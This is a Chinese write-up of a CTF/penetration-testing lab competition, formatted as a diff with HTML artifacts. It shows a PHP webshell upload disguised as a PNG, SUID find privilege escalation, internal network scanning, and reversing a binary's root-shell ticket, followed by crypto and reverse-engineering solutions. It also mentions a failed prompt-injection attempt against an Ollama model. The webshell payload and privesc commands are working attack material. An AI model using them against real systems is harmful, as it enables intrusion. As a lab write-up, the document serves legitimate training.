+Accept-Language: zh-CN,zh;q=0.9,en;q=0.8
+Origin: http://10.11.133.99
+Cache-Control: max-age=0
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/147.0.0.0 Safari/537.36
+Content-Length: 721
+------WebKitFormBoundaryjtjXAELmDO7rHwwg
+Content-Disposition: form-data; name="action"
+upload_file
+------WebKitFormBoundaryjtjXAELmDO7rHwwg
+Content-Disposition: form-data; name="attachment"; filename="aaa.php"
+Content-Type: image/png
+{{unquote("\x89PNG\x0d\x0a\x1a\x0a\x00\x00\x00\x0dIHDR\x00\x00\x00\x05\x00\x00\x00\x04\x08\x06\x00\x00\x00F3\xf5@\x00\x00\x00\x01sRGB\x00\xae\xce\x1c\xe9\x00\x00\x00\x04gAMA\x00\x00\xb1\x8f\x0b\xfca\x05\x00\x00\x00\x09pHYs\x00\x00\x0e\xc3\x00\x00\x0e\xc3\x01\xc7o\xa8d\x00\x00\x00!IDAT\x18Wc\x9c\xb2\xfd\xcc\x7f\x06\x28\xf8\x0fe11\xfcg\x02\xf2P1\x90\xc4\x04X\x04\x19\x18\x00\x93\x0a\x0a!C\xd6\xf8X\x00\x00\x00\x00IEND\xaeB`\x82")}}&lt;?php eval($_POST[1]);?&gt;
+------WebKitFormBoundaryjtjXAELmDO7rHwwg--
+</code></pre>
+<p>低权限,发现suid:<code>-rwsr-xr-x 1 root root /usr/bin/find</code></p>
+<p>find提权, 拿到flag</p>
+<p><code>cmsapp@dmz-cms:/tmp$ find . -exec cat /f1ag \; -quit flag1: flag{faafcf92d6744ba293479c80fd600be8}</code></p>
+<p>发现双网卡, 上传fscan扫内网网段</p>
+<pre><code>cmsapp@dmz-cms:/tmp$ ./xiaomi_linux -h 192.168.7.8/24
+
+&amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp;_ &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; _
+&amp;nbsp; &amp;nbsp; &amp;nbsp; (_) &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; (_)
+&amp;nbsp;__ &amp;nbsp;___ &amp;nbsp;__ _ &amp;nbsp;___ &amp;nbsp; &amp;nbsp;_ __ ___ &amp;nbsp;_
+&amp;nbsp;\ \/ | |/ _' |/ _ \ &amp;nbsp;| '_ ' _ \| |
+&amp;nbsp; &gt; &amp;nbsp;&lt;| | (_| | (_) | | | | | | | |
+&amp;nbsp;/_/\_|_|\__,_|\___/ &amp;nbsp;|_| |_| |_|_|
+
+&amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp;version: 100 Pro Max
+start infoscan
+trying RunIcmp2
+The current user permissions unable to send icmp packets
+start ping
+(icmp) Target 192.168.7.2 &amp;nbsp; &amp;nbsp; is alive
+(icmp) Target 192.168.7.8 &amp;nbsp; &amp;nbsp; is alive
+(icmp) Target 192.168.7.13 &amp;nbsp; &amp;nbsp;is alive
+(icmp) Target 192.168.7.51 &amp;nbsp; &amp;nbsp;is alive
+(icmp) Target 192.168.7.83 &amp;nbsp; &amp;nbsp;is alive
+(icmp) Target 192.168.7.128 &amp;nbsp; is alive
+[*] Icmp alive hosts len is: 6
+192.168.7.51:80 open
+192.168.7.128:22 open
+192.168.7.8:80 open
+192.168.7.83:22 open
+192.168.7.51:22 open
+192.168.7.13:22 open
+192.168.7.83:21 open
+192.168.7.8:22 open
+192.168.7.2:53 open
+192.168.7.83:8092 open
+192.168.7.13:11434 open
+[*] alive ports len is: 11
+start vulscan
+[*] WebTitle http://192.168.7.51 &amp;nbsp; &amp;nbsp; &amp;nbsp; code:200 len:595 &amp;nbsp; &amp;nbsp;title:Directory listing for /
+[*] WebTitle http://192.168.7.13:11434 code:200 len:17 &amp;nbsp; &amp;nbsp; title:None
+[+] InfoScan http://192.168.7.51 &amp;nbsp; &amp;nbsp; &amp;nbsp; [目录遍历]
+[*] WebTitle http://192.168.7.8 &amp;nbsp; &amp;nbsp; &amp;nbsp; &amp;nbsp;code:200 len:6510 &amp;nbsp; title:首页 | 华讯内容管理系统
+[*] WebTitle http://192.168.7.83:8092 &amp;nbsp;code:404 len:117 &amp;nbsp; &amp;nbsp;title:None
+[+] ftp 192.168.7.83:21:anonymous
+&amp;nbsp; &amp;nbsp;[-&gt;]pub
+</code></pre>
+<ul>
+<li>• http://192.168.7.51能拿到相关固件和依赖, 是一个题目说的protokms系统</li>
+</ul>
+<p><img decoding="async" src="https://mmbiz.qpic.cn/sz_mmbiz_png/L5p13fmOxK2SZmntiaAzwL5SmHf0XpZicXO6IeZU670LmLYZucFVE8YBtjYkurKzeK8XGPEfyDdicscmQJxbr3b7YK16mP93FDiaWVyguOtK13o/640?wx_fmt=png&from=appmsg&watermark=1" alt="" /></p>
+<p>保护:</p>
+<p><code>checksec</code>:</p>
+<ul>
+<li>• Full RELRO</li>
+<li>• Canary</li>
+<li>• NX</li>
+<li>• PIE</li>
+<li>• SHSTK</li>
+<li>• IBT</li>
+</ul>
+<p>同时程序启动时还装了 seccomp，常规&nbsp;<code>open/openat/execve/mmap/mprotect/socket/fork</code>&nbsp;都被拦。</p>
+<p>所以当时就没有细看了, 赛后分析发现程序会直接&nbsp;<strong>READ id=0</strong>.程序启动时会先尝试读取<code>/etc/passwd.keys</code>到0号槽，然后没有鉴权，READ 会把6 号槽里
+的secret_key原样回出来，这里可能会泄露关键信息。</p>
+<p>还可以考虑openat2，由于是赛后打的，就默认kernel&gt;5.6吧，但是赛中有限时间orw还真不好出()，可能就是直接读<code>/etc/passwd.keys</code>然后继续渗透，这里就简单贴一下orw思路了(实现任意文件读)</p>
+<ol>
+<li>1. 用 UAF 做稳定 fastbin 布局</li>
+<li>2. 把分配打进&nbsp;<code>.bss</code>，拿全局槽位任意读写</li>
+<li>3. 用&nbsp;<code>environ -&gt; auxv -&gt; AT_RANDOM</code>&nbsp;拿&nbsp;<code>pointer_guard</code></li>
+<li>4. 伪造&nbsp;<code>__exit_funcs</code></li>
+<li>5.&nbsp;<code>setcontext + syscall(openat2) + read/write</code>&nbsp;完成任意文件读</li>
+</ol>
+<ul>
+<li>• http://192.168.7.13:11434是个ollama服务, 当时环境无法实现ollama未授权RCE, 看模型/api/tags存在一个0.5B的千问模型, 尝试提示词注入些信息未果</li>
+<li>• http://192.168.7.83:8092是个spring服务, 扫目录存在/actuator路由, 里面存在gateway, 能想到打spring gateway rce, 但是工具梭哈失败, 手动尝试CVE-2025-41243最新的绕过rce也失败</li>
+</ul>
+<p><img decoding="async" src="https://mmbiz.qpic.cn/mmbiz_png/L5p13fmOxK0QxQw2XVSibEOdfYicYqEoqpzsVAzWzrTxukzpicTFVwozPp9FofFy5lbeKrvHlUceQI6C13Xu6PYgEpour5oiaUXIYibWgpTYjQao/640?wx_fmt=png&from=appmsg&watermark=1" alt="" />只好先进ftp内看看, 从里面下载了个jar包
+<img decoding="async" src="https://mmbiz.qpic.cn/sz_mmbiz_png/L5p13fmOxK28lKm0VqMrk8jGOZoUiapIhTR3wXJPGrI3zA5LeMK4Ev5VBFPTZ4namYtCATKtyrdMR6ueCnWrv8LviaozsT4MaeLqwIFKQ4gRA/640?wx_fmt=png&from=appmsg&watermark=1" alt="" /><img decoding="async" src="https://mmbiz.qpic.cn/sz_mmbiz_png/L5p13fmOxK3W86icezlUURiaZicvEM0VicUdZMDhYKh2RBdIlWf4BQojfFsvDo4T2MpiaLetP5INr9BFByTRhf8VCvBadUwEFM3LcQaZIvnmaTL8/640?wx_fmt=png&from=appmsg&watermark=1" alt="" /></p>
+<p>发现存在/analyze路由 其中在<code>AnalyzerController.class</code>里会<code>new AnalyzerBean</code>，随后调用<code>readObject()；</code>而<code>AnalyzerBean.class</code>的&nbsp;<code>readObject()</code>会做<code>Base64 -&gt; GZIP -&gt; ObjectInputStream.readObject()</code>。这就是标准 Java 反序列化 RCE 点。</p>
+<p><img decoding="async" src="https://mmbiz.qpic.cn/mmbiz_png/L5p13fmOxK2cOZlPStPRlfDBarcQibTzaqaxtiaZCicicj3yX00brUfwFmy9ia4mcYtFazOuftvDSBDRLHWCx4NJNQFsFnUYuUZH9bzDY1saxHN8/640?wx_fmt=png&from=appmsg&watermark=1" alt="" /></p>
+<p>但/analyze 先校验&nbsp;<strong>X-Token == tokenBean.generateToken()</strong>，而 TokenBean.class 的 generateToken() 每次都会重新走<code>SecureRandom.getInstanceStrong()</code>和<code>System.nanoTime()</code>生成新值；控制器比的是“本次新生成”的 token，不是固定的<code>serialVersionUID</code>。所以直接伪造<code>X-Token</code>基本不可行</p>
+<p>而赛中若是打gateway路由refresh失效, 疑似是被禁了, 那么这个站应该是少东西, 目前没法继续利用</p>
+<ul>
+<li>• 192.168.7.128:22可以连上 ssh [email&#160;protected] &#8220;ctf&#8221; 目录下存在名为judo的二进制文件</li>
+</ul>
+<p><img decoding="async" src="https://mmbiz.qpic.cn/sz_mmbiz_png/L5p13fmOxK1nQrreMG3cYiaMwQNrvJh2SDGOwbH951Vq2afNXKmR4eyIrIibJ32dicvf6rmYV8awkEPkaWrn70K8uHrhPbq90KCox7uafLufts/640?wx_fmt=png&from=appmsg" alt="" /></p>
+<p>当时以为是打pwn， 后面发现实际上没有常规的栈溢出、堆利用或者 GOT 劫持，核心是一个被花指令和自修改代码包起来的隐藏校验器。
+拿到正确的 16 字节 ticket 后，程序会直接执行：</p>
+<pre><code>setuid(0);
+setgid(0);
+execle("/bin/bash",&amp;nbsp;"bash",&amp;nbsp;NULL, &amp;envp);
+</code></pre>
+<p>所以本质上是一个“找 ticket -&gt; 拿 shell”的题。</p>
+<p>但当时赛场没时间调出来了, 后续都在看ctf赛道, 这里贴一下赛后的分析</p>
+<pre><code>## 程序主逻辑
+
+从 `main` 开始看，程序流程很短：
+
+1. `clearenv()` 清空环境变量
+2. 输出欢迎信息
+3. `fgets(buf, 64, stdin)`
+4. 去掉换行
+5. 如果长度不是 `16`，直接 `_exit(1)`
+
+IDA 导出的伪代码会误导你，以为这里只做了一个长度判断就结束了，但实际汇编里后面还有一段关键逻辑：
+</code></pre>
+<p>asm
+1449: e8 00 00 00 00 &nbsp; &nbsp;call 144e
+144e: 48 83 04 24 2a &nbsp; &nbsp;add qword ptr [rsp], 0x2a
+1453: c3 &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp;ret
+1454: lea rax, [rbp-0x50]
+1458: lea rdx, [rip+0x5c38] &nbsp; ; &#8220;s3cRet<em>t1CkET</em>!!&#8221;
+1465: call strcmp</p>
+<pre><code>这里的 `call 144e` 会先把返回地址 `144e` 压栈，然后 `add [rsp], 0x2a` 把返回地址改成 `1454 + 0x2a = 1478`，最后 `ret`。
+也就是说：
+
+- 只要输入长度是 16，就不会真的执行 `strcmp`
+- 字符串 `s3cRet_t1CkET_!!` 只是烟雾弹
+
+## 真正的校验入口
+
+被跳转到的位置是：
+</code></pre>
+<p>asm
+1478: lea rax, [rip+0x8b81] &nbsp; ; 0xa000
+1499: call mprotect
+14c1: movzx eax, byte ptr [rax+rdx]
+14cf: xor eax, 0x37
+14de: mov byte ptr [rax+rdx], cl
+…
+151d: call r8
+1523: cmp dword ptr [rbp-0x6c], 1
+1529: call sub_12C9</p>
+<pre><code>逻辑是：
+
+1. 把 `0xa000` 开始的 `0x4000` 字节区域改成可执行
+2. 对这段区域逐字节 `xor 0x37`
+3. 把它当函数调用
+4. 如果返回值等于 `1`，进入 `sub_12C9()`，拿 shell
+
+所以这题的关键就是把 `0xa000` 里的隐藏函数逆出来。
+
+## 隐藏函数的结构
+
+这段隐藏函数并不是普通函数，而是很多层“自修改跳板”：
+
+- 一小段代码先给后面 0x25/0x26/0x29 个字节加上某个常量
+- 跳到刚刚修好的下一段
+- 下一段继续修补后续代码
+- 最终把整个真实校验逻辑逐步展开
+
+直接静态看会很乱，所以更好的办法是：
+
+1. 先把 `.data` 区域整体 `xor 0x37`
+2. 用模拟执行把所有自修改都跑完
+3. 提取真正执行过的指令流
+
+还原后可以发现，这个隐藏函数本质上做了两层表运算。
+
+## 第一层：16 字节输入 -&gt; 4 个 32 位中间值
+
+`arg1 = 0x2020`，这里放了 `16` 张表，每张表大小是 `0x400`，也就是：
+
+- 每张表 256 项
+- 每项 4 字节
+
+输入 16 字节分成 4 组，每组 4 字节，各自做异或：
+</code></pre>
+<p>text
+w0 = T0[in0] &nbsp;^ T1[in1] &nbsp;^ T2[in2] &nbsp;^ T3[in3]
+w1 = T4[in4] &nbsp;^ T5[in5] &nbsp;^ T6[in6] &nbsp;^ T7[in7]
+w2 = T8[in8] &nbsp;^ T9[in9] &nbsp;^ T10[in10] ^ T11[in11]
+w3 = T12[in12] ^ T13[in13] ^ T14[in14] ^ T15[in15]</p>
+<pre><code>然后把四个 `uint32` 按小端拆成 16 个字节。
+
+## 第二层：16 个中间字节 -&gt; 与目标常量比较
+
+`arg2 = 0x6020`，这里放了 `16` 张字节表，每张表大小 `0x100`。
+每个中间字节再经过一张单字节查表，然后和 `arg3 = 0x7020` 开始的 16 字节目标值比较。
+
+比较顺序不是线性的，而是一个固定置换。逆出来后对应关系如下：
+</code></pre>
+<p>text
+mid[0] &nbsp;&#8211;table0&#8211;&gt; &nbsp;target[0]
+mid[1] &nbsp;&#8211;table13&#8211;&gt; target[13]
+mid[2] &nbsp;&#8211;table10&#8211;&gt; target[10]
+mid[3] &nbsp;&#8211;table7&#8211;&gt; &nbsp;target[7]
+mid[4] &nbsp;&#8211;table4&#8211;&gt; &nbsp;target[4]
+mid[5] &nbsp;&#8211;table1&#8211;&gt; &nbsp;target[1]
+mid[6] &nbsp;&#8211;table14&#8211;&gt; target[14]
+mid[7] &nbsp;&#8211;table11&#8211;&gt; target[11]
+mid[8] &nbsp;&#8211;table8&#8211;&gt; &nbsp;target[8]
+mid[9] &nbsp;&#8211;table5&#8211;&gt; &nbsp;target[5]
+mid[10] &#8211;table2&#8211;&gt; &nbsp;target[2]
+mid[11] &#8211;table15&#8211;&gt; target[15]
+mid[12] &#8211;table12&#8211;&gt; target[12]
+mid[13] &#8211;table9&#8211;&gt; &nbsp;target[9]
+mid[14] &#8211;table6&#8211;&gt; &nbsp;target[6]
+mid[15] &#8211;table3&#8211;&gt; &nbsp;target[3]</p>
+<pre><code>因为第二层每张表都是 256 -&gt; 256 的字节映射，所以可以直接反查出唯一的 16 个中间字节：
+</code></pre>
+<p>text
+34 88 8b 85 3b 2b 61 03 14 26 28 ae 3e c1 b6 3b</p>
+<pre><code>对应的 4 个 32 位目标值是：
+</code></pre>
+<p>text
+0x858b8834
+0x03612b3b
+0xae282614
+0x3bb6c13e</p>
+<pre><code>## 求解输入
+
+现在问题就变成：对每组 4 字节，求解
+</code></pre>
+<p>text
+T0[a] ^ T1[b] ^ T2[c] ^ T3[d] = target</p>
+<pre><code>暴力是 `256^4`，略大。
+但这题天然适合 `meet-in-the-middle`：
+
+1. 先枚举前两字节，存 `T0[a] ^ T1[b]`
+2. 再枚举后两字节，求需要的值 `target ^ T2[c] ^ T3[d]`
+3. 在哈希表里查找
+
+每组只要大约 `2 * 256^2` 的规模，4 组很快就能出答案。
+
+最终求得唯一解：
+</code></pre>
+<p>text
+Dug&amp;?MUb$~y=b5cu</p>
+<pre><code>十六进制：
+</code></pre>
+<p>text
+44 75 67 26 3f 4d 55 62 24 7e 79 3d 62 35 63 75</p>
+<pre><code>## 最终利用
+
+本地/远程只需要发送这 16 字节 ticket：
+</code></pre>
+<p>text
+Dug&amp;?MUb$~y=b5cu</p>
+<pre><code>命中后程序返回 `1`，随后进入：
+</code></pre>
+<p>c
+setuid(0);
+setgid(0);
+execle(&#8220;/bin/bash&#8221;, &#8220;bash&#8221;, NULL, &amp;envp);</p>
+<pre><code>```
+
+## CTF
+
+### Web-JavaUnbound
+
+明显的反序列化入口, java-chains一把梭
+
+![](https://mmbiz.qpic.cn/sz_mmbiz_png/L5p13fmOxK0dficfncib5tKPPxnJy7C4STAfgQic7gcIfXLZSmZPFic1gFspN1ibT7NsUP43yiaqdnicr1wtzotwNzkSrFKQ7smNrH6iaenCK34YXR0/640?wx_fmt=png&amp;from=appmsg&amp;watermark=1#imgIndex=7)![](https://mmbiz.qpic.cn/sz_mmbiz_png/L5p13fmOxK2ic0LicVpSjxxTWodXfAC2IERde3p0icOoPBwzVtG0eicMvZE8TxYpRMcBNAsJaiaQtmdsibnq4hQZZnlCI1X95BcZH5MZpzUcdIfT8/640?wx_fmt=png&amp;from=appmsg&amp;watermark=1#imgIndex=8)![](https://mmbiz.qpic.cn/mmbiz_png/L5p13fmOxK1GGqRw5ObNiahibZSNlE17RBxktfHTZQ8X6XJ7zGgowIqgfu0WUw5reTnbK1xMEGcRfUx8dvuMZUfWxXWK7yQVzy95XGh15nJ7g/640?wx_fmt=png&amp;from=appmsg&amp;watermark=1#imgIndex=9)![](https://mmbiz.qpic.cn/mmbiz_png/L5p13fmOxK1hmyicxGfcGZ8FNaKiaf2xicsslZjosRw9ia2qWfKEcSwU2Tp5O2Sgib4iatMfFkoGCxdPTmicWo2T96AVV1CK6V8p4kNHtpNKLEicSlw/640?wx_fmt=png&amp;from=appmsg&amp;watermark=1#imgIndex=10)
+
+### AI-LatticeCNN
+
+模拟CNN特征提取 → 构建LWE公开矩阵 → 有限域求逆 → 小噪声暴力枚举 → 恢复秘密向量 → SHA-256派生密钥 → AES解密密文
+</code></pre>
+<p>import numpy as np
+from itertools import product
+import hashlib
+from Crypto.Cipher import AES</p>
+<p>q = 65537
+noise_bound = 2</p>
+<p>K1 = np.array([[1,0,-1],[2,0,-2],[1,0,-1]], dtype=np.int64)
+K2 = np.array([[1,2,1],[0,0,0],[-1,-2,-1]], dtype=np.int64)
+MIX = np.array([
+&nbsp; &nbsp; [ &nbsp;5312, 11457, 22011, &nbsp;991, 30123, 441, 12009, 17777],
+&nbsp; &nbsp; [ 20001, &nbsp;9182, &nbsp;7711, 5412, &nbsp;1322, 9911, 4444, 25111],
+&nbsp; &nbsp; [ 31111, &nbsp; 721, 18008, 6191, 17001, 1200, 9222, &nbsp;6611],
+&nbsp; &nbsp; [ 12345, 22222, &nbsp;3333, 8765, 11111, 7001, 8080, 19001],
+&nbsp; &nbsp; [ 55555, &nbsp;1111, 22221, 3333, &nbsp;4444, 5555, 6666, &nbsp;7777],
+&nbsp; &nbsp; [ &nbsp;9012, 34001, &nbsp;8123, 9101, 12001, 1300, 4441, &nbsp;7771],
+&nbsp; &nbsp; [ 16001, 17001, 18001, 19001, 20001, 21001, 22001, 23001],
+&nbsp; &nbsp; [ 54321, 12321, &nbsp;7777, 9999, 13579, 2468, 1111, 22229],
+], dtype=np.int64) % q</p>
+<p>inputs = np.load(&#8216;input.npy&#8217;)
+outputs = np.load(&#8216;output.npy&#8217;).astype(np.int64)</p>
+<p>def conv_valid(x, k):
+&nbsp; &nbsp; h, w = x.shape; kh, kw = k.shape
+&nbsp; &nbsp; out = np.zeros((h-kh+1, w-kw+1), dtype=np.int64)
+&nbsp; &nbsp; for i in range(h-kh+1):
+&nbsp; &nbsp; &nbsp; &nbsp; for j in range(w-kw+1):
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; out[i, j] = int(np.sum(x[i:i+kh, j:j+kw] * k))
+&nbsp; &nbsp; return out</p>
+<p>def relu(x):
+&nbsp; &nbsp; return np.maximum(x, 0)</p>
+<p>def avgpool2x2(x):
+&nbsp; &nbsp; out = np.zeros((2, 2), dtype=np.int64)
+&nbsp; &nbsp; for i in range(2):
+&nbsp; &nbsp; &nbsp; &nbsp; for j in range(2):
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; block = x[2<em>i:2</em>i+2, 2<em>j:2</em>j+2]
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; out[i, j] = int(np.sum(block) // 4)
+&nbsp; &nbsp; return out</p>
+<p>def feature(x):
+&nbsp; &nbsp; c1 = avgpool2x2(relu(conv<em>valid(x, K1)))
+&nbsp; &nbsp; c2 = avgpool2x2(relu(conv</em>valid(x, K2)))
+&nbsp; &nbsp; base = np.concatenate([c1.reshape(-1), c2.reshape(-1)]).astype(np.int64)
+&nbsp; &nbsp; return (MIX @ base) % q</p>
+<p>def inv_mod(M, mod):
+&nbsp; &nbsp; M = M.astype(np.int64) % mod
+&nbsp; &nbsp; n = M.shape[0]
+&nbsp; &nbsp; aug = np.concatenate([M, np.eye(n, dtype=np.int64)], axis=1)
+&nbsp; &nbsp; row = 0
+&nbsp; &nbsp; for col in range(n):
+&nbsp; &nbsp; &nbsp; &nbsp; pivot = None
+&nbsp; &nbsp; &nbsp; &nbsp; for r in range(row, n):
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if aug[r, col] % mod != 0:
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; pivot = r; break
+&nbsp; &nbsp; &nbsp; &nbsp; if pivot is None: raise ValueError(&#8216;singular matrix&#8217;)
+&nbsp; &nbsp; &nbsp; &nbsp; if pivot != row: aug[[row, pivot]] = aug[[pivot, row]]
+&nbsp; &nbsp; &nbsp; &nbsp; inv = pow(int(aug[row, col]), -1, mod)
+&nbsp; &nbsp; &nbsp; &nbsp; aug[row] = (aug[row] * inv) % mod
+&nbsp; &nbsp; &nbsp; &nbsp; for r in range(n):
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if r != row and aug[r, col] % mod != 0:
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; factor = aug[r, col] % mod
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; aug[r] = (aug[r] &#8211; factor * aug[row]) % mod
+&nbsp; &nbsp; &nbsp; &nbsp; row += 1
+&nbsp; &nbsp; return aug[:, n:] % mod</p>
+<p>A = np.array([feature(x) for x in inputs], dtype=np.int64)
+if len(A) &lt; 8: raise ValueError(&#8220;Need at least 8 samples to invert matrix&#8221;)</p>
+<p>M = A[:8].copy()
+Minv = inv_mod(M, q)
+b = outputs[:8].copy() % q &nbsp;# 🔑 强制取模防溢出</p>
+<p>secret = None
+print(f&#8221;[<em>] Brute-forcing noise space ({5</em><em>noise<em>bound</em>2+1}^8 combinations)…&#8221;)
+for e in product(range(-noise</em>bound, noise<em>bound + 1), repeat=8):
+&nbsp; &nbsp; e</em>vec = np.array(e, dtype=np.int64) % q
+&nbsp; &nbsp; s = (Minv @ ((b &#8211; e_vec) % q)) % q</p>
+<p>&nbsp; &nbsp; pred = (A @ s) % q
+&nbsp; &nbsp; diff = (outputs % q &#8211; pred) % q &nbsp;# 🔑 统一模域比较
+&nbsp; &nbsp; signed = np.where(diff &gt; q // 2, diff &#8211; q, diff)
+&nbsp; &nbsp; if np.all(np.abs(signed) &lt;= noise_bound):
+&nbsp; &nbsp; &nbsp; &nbsp; secret = s; break</p>
+<p>if secret is None: raise SystemExit(&#8216;secret not found&#8217;)</p>
+<p>secret<em>center = [int(x) if x <= q // 2 else int(x - q) for x in secret]
+print('secret</em>mod&#8217;, secret.tolist())
+print(&#8216;secret<em>center&#8217;, secret</em>center)</p>
+<p>secret<em>str = &#8216;,&#8217;.join(str(x) for x in secret</em>center)
+key = hashlib.sha256(secret_str.encode()).digest()[:16]</p>
+<p>try:
+&nbsp; &nbsp; cipher = open(&#8216;cipher.bin&#8217;, &#8216;rb&#8217;).read()
+&nbsp; &nbsp; pt = AES.new(key, AES.MODE_ECB).decrypt(cipher)
+&nbsp; &nbsp; pad = pt[-1]
+&nbsp; &nbsp; if 1 &lt;= pad &lt;= 16 and pt[-pad:] == bytes([pad]) * pad:
+&nbsp; &nbsp; &nbsp; &nbsp; pt = pt[:-pad]
+&nbsp; &nbsp; print(&#8216;plaintext&#8217;, pt.decode(errors=&#8217;replace&#8217;))
+except FileNotFoundError:
+&nbsp; &nbsp; print(&#8220;[-] cipher.bin not found. Check file path.&#8221;)
+except Exception as e:
+&nbsp; &nbsp; print(f&#8221;[-] AES decryption failed: {e}&#8221;)</p>
+<pre><code>### RE-DokiLogic
+
+附件是一个 Ren'Py 游戏。
+
+这题最后的 flag：
+</code></pre>
+<p>flag{f17c53c3-dc26-46b1-b373-2ca00a6a6721}</p>
+<pre><code>1. 1. 先找真正的逻辑
+
+目录里有&amp;nbsp;`dokigame.exe`，但这个基本只是 Ren'Py 的启动器。真正和剧情、输入判断有关的代码一般在&amp;nbsp;`game/script.rpyc`。
+
+先看一下&amp;nbsp;`script.rpyc`&amp;nbsp;文件头：
+</code></pre>
+<p>52 45 4e 50 59 20 52 50 43 32
+RENPY RPC2</p>
+<pre><code>这是 Ren'Py 的 rpyc 格式。前面是 chunk 表，`RENPY RPC2`&amp;nbsp;占 10 字节，后面每一项是 3 个小端&amp;nbsp;`uint32`：
+</code></pre>
+<p>slot, offset, length</p>
+<pre><code>遇到&amp;nbsp;`0, 0, 0`&amp;nbsp;结束。后面的数据是 zlib 压缩的。
+
+先把 rpyc 里的 zlib 数据解出来：
+</code></pre>
+<p>from&nbsp;pathlib&nbsp;import&nbsp;Path
+import&nbsp;struct
+import&nbsp;zlib</p>
+<p>raw = Path(&#8216;game/script.rpyc&#8217;).read_bytes()
+print(raw[:10])</p>
+<p>off =&nbsp;10
+chunks = []
+while&nbsp;True:
+&nbsp; &nbsp; slot, start, size = struct.unpack(&#8216;&lt;III&#8217;, raw[off:off+12])
+&nbsp; &nbsp; off +=&nbsp;12
+&nbsp; &nbsp; if&nbsp;slot ==&nbsp;0&nbsp;and&nbsp;start ==&nbsp;0&nbsp;and&nbsp;size ==&nbsp;0:
+&nbsp; &nbsp; &nbsp; &nbsp; break
+&nbsp; &nbsp; chunks.append((slot, start, size))</p>
+<p>print(chunks)</p>
+<p>payload = zlib.decompress(raw[chunks[0][1]:chunks[0][1] + chunks[0][2]])
+print(len(payload))
+Path(&#8216;script<em>payload.bin&#8217;).write</em>bytes(payload)</p>
+<pre><code>脚本跑完后会得到两个 chunk，第一段解压后大约 196 KB。这个 payload 里能看到不少源码字符串，重点看释放&amp;nbsp;`.1.exe`&amp;nbsp;和输入判断相关的片段。
+
+1. 2. 找到外层校验逻辑
+
+payload 里能搜到一段类似这样的代码：
+</code></pre>
+<p>import&nbsp;subprocess
+import&nbsp;os</p>
+<p>_f =&nbsp;b&#8217;MZ…&#8217;</p>
+<p>with&nbsp;open(&#8216;.1.exe&#8217;,&nbsp;&#8216;wb&#8217;)&nbsp;as&nbsp;llll11ll1l11:
+&nbsp; &nbsp; llll11ll1l11.write(_f)</p>
+<p>l11l1ll111l1 = subprocess.run(&#8216;./.1.exe&#8217;, stdout=subprocess.PIPE).stdout
+os.remove(&#8216;.1.exe&#8217;)</p>
+<p>ll111l11l111 = l11l1ll111l1.decode(&#8216;latin-1&#8217;)</p>
+<pre><code>也就是说，游戏启动后会把&amp;nbsp;`_f`&amp;nbsp;里的 PE 写成&amp;nbsp;`.1.exe`，运行它，把 stdout 保存下来，然后删掉文件。
+
+继续往下看输入判断：
+</code></pre>
+<p>def&nbsp;l11111l1ll1l(ll1llll1l11l):
+&nbsp; &nbsp; llll1l111ll1 =&nbsp;35
+&nbsp; &nbsp; return&nbsp;&#8221;.join((chr(ord(ll1l111ll11l) ^ llll1l111ll1)&nbsp;for&nbsp;ll1l111ll11l&nbsp;in&nbsp;ll1llll1l11l))</p>
+<p>user<em>input = renpy.input(&#8216;just input your answer: &#8216;, length=60)
+user</em>input = user<em>input.strip()
+encry</em>input = l11111l1ll1l(user_input)</p>
+<p>if&nbsp;encry_input == ll111l11l111:
+&nbsp; &nbsp; # correct</p>
+<pre><code>到这里题目的结构就清楚了：
+</code></pre>
+<p>用户输入 &#8211;xor 35&#8211;&gt; encry_input
+.1.exe stdout &#8212;&#8212;&#8211;&gt; ll111l11l111</p>
+<p>要求 encry_input == ll111l11l111</p>
+<pre><code>`35`&amp;nbsp;是十进制，也就是&amp;nbsp;`0x23`。
+
+后面继续拿&amp;nbsp;`.1.exe`&amp;nbsp;的 stdout。
+
+1. 3. 拿到&amp;nbsp;`.1.exe`&amp;nbsp;的输出
+
+`.1.exe`&amp;nbsp;不是单独的附件，它就在&amp;nbsp;`_f = b'MZ...'`&amp;nbsp;这个 bytes literal 里。直接从 payload 里切出来即可。
+</code></pre>
+<p>from&nbsp;pathlib&nbsp;import&nbsp;Path
+import&nbsp;ast</p>
+<p>payload = Path(&#8216;script<em>payload.bin&#8217;).read</em>bytes()</p>
+<p>start = payload.find(b&#8217;_f = b&#8217;)
+end = payload.find(b&#8221;\nwith open(&#8216;.1.exe'&#8221;, start)</p>
+<p>exe<em>literal = payload[start +&nbsp;len(b&#8217;</em>f = &#8216;):end].decode(&#8216;utf-8&#8242;, errors=&#8217;replace&#8217;)
+exe<em>data = ast.literal</em>eval(exe_literal)</p>
+<p>Path(&#8216;.1.exe&#8217;).write<em>bytes(exe</em>data)
+print(len(exe<em>data), exe</em>data[:2])</p>
+<pre><code>输出：
+</code></pre>
+<p>67011 b&#8217;MZ&#8217;</p>
+<pre><code>这个&amp;nbsp;`.1.exe`&amp;nbsp;本身带 UPX 壳，不过这题里它的作用已经被外层脚本限定死了：只需要它的 stdout。
+
+直接运行：
+</code></pre>
+<p>./.1.exe | xxd -g1</p>
+<pre><code>得到 36 字节：
